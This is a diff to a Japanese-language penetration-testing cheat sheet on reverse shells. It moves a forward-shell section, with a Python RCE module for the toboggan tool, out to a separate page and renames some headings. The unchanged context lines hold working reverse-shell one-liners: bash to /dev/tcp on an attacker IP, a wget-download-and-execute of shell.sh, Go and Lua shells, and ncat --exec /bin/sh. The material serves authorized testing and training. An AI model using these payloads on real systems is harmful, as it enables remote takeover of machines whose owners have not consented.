@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>フォワードシェル
-
-RCEが利用可能でも、ファイアウォール、NAT、またはアウトバウンド通信のフィルタリングによってリバースシェルがブロックされる場合、RCEチャネル経由のフォワードシェルで、セミインタラクティブなセッションを確立できます。<sup>[[12]](#references)</sup>
-
-この用途におすすめのツールは[toboggan](https://github.com/n3rada/toboggan.git)です。コマンド実行の仕組みを対話型セッションとして利用できます。<sup>[[12]](#references)</sup>
-
-tobogganを使用するには、対象システムのRCE環境に合わせてPythonモジュールを作成します。このモジュールのインターフェースには、コマンドの出力を返す`execute(command, timeout)`関数が必要です。<sup>[[12]](#references)</sup>たとえば、`nix.py`という名前のモジュールは、次のように構成できます。
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-tobogganの現行のコマンドライン形式でモジュールを実行します。<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-これにより対話型セッションが開始されます。組み込みのBurp Suiteバックエンドを使う場合は、`toboggan --request burp_request.xml`を使用します。コマンドラッパーのバックエンドを使う場合は、`toboggan --exec-wrapper '<command_template>'`を使用します。<sup>[[12]](#references)</sup>
-
-もう1つの選択肢として、`IppSec`のフォワードシェル実装[**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell)があります。<sup>[[13]](#references)</sup>
-
-次の部分を変更する必要があります：<sup>[[13]](#references)</sup>
-
-- 脆弱なホストのURL
-- ペイロードのプレフィックスとサフィックス（あれば）
-- ペイロードの送信方法（ヘッダー？データ？追加情報？）
-
-その後、**コマンドを送信**するか、**`upgrade`コマンド**を使って完全なPTYを取得できます。実装では約1.3秒間隔で出力をポーリングします。<sup>[[13]](#references)</sup>
+既存のRCEチャネルは機能しているものの、ファイアウォール、NAT、またはアウトバウンドフィルタリングによってコネクトバックシェルがブロックされる場合は、代わりに[RCEチャネル経由のフォワードシェル](../forward-shells-over-rce.md)を使用してください。
 
 ## Netcat
 
@@ -234,7 +186,7 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <
 
 認証が必要なプロキシの場合、Ncatでは`--proxy-auth`または`NCAT_PROXY_AUTH`を指定できます（後者を使うと、コマンド引数に認証情報を含めずに済みます）。<sup>[[23]](#references)</sup>宛先ホスト名は、デフォルトではプロキシによって名前解決されます。ローカルでの名前解決が必要な場合に限り、`--proxy-dns local`を使います。<sup>[[23]](#references)</sup>プロキシが`CONNECT`以外にTLSやアプリケーションプロトコルを要求する場合は、ポート443なら通常のシェルを偽装できると考えず、適切な暗号化トランスポートを使用してください。WebSocketベースのトランスポートについては、[トンネリングとポートフォワーディング](../tunneling-and-port-forwarding.md)を参照してください。<sup>[[22]](#references)[[24]](#references)</sup>
 
-## Golang
+## <span class="translation-source-anchor" id="golang"></span>Go言語
 
 ```bash
 echo 'package main;import"os/exec";import"net";func main(){c,_:=net.Dial("tcp","192.168.0.134:8080");cmd:=exec.Command("/bin/sh");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/t.go && go run /tmp/t.go && rm /tmp/t.go
@@ -249,7 +201,7 @@ lua -e "require('socket');require('os');t=socket.tcp();t:connect('10.0.0.1','123
 lua5.1 -e 'local host, port = "127.0.0.1", 4444 local socket = require("socket") local tcp = socket.tcp() local io = require("io") tcp:connect(host, port); while true do local cmd, status, partial = tcp:receive() local f = io.popen(cmd, 'r') local s = f:read("*a") f:close() tcp:send(s) if status == "closed" then break end end tcp:close()'
 ```
 
-## NodeJS
+## Node.js
 
 ```javascript
 (function(){
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash リファレンスマニュアル：リダイレクト](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Bash リファレンスマニュアル：Bash の起動](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [トボガン](https://github.com/n3rada/toboggan)
-- [13] [フォワードシェル](https://github.com/IppSec/forward-shell)
 - [14] [Global Socket の導入手順](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
